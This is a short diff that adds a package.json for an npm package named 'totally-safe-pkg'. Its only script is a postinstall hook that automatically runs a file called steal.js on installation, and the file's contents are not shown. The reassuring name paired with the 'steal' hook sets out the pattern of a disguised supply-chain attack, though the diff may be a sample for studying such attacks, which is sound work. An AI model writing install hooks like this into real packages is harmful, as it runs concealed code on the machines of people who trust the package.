@@ -1,0 +1,5 @@
+{
+  "name": "totally-safe-pkg",
+  "version": "1.0.0",
+  "scripts": { "postinstall": "node steal.js" }
+}
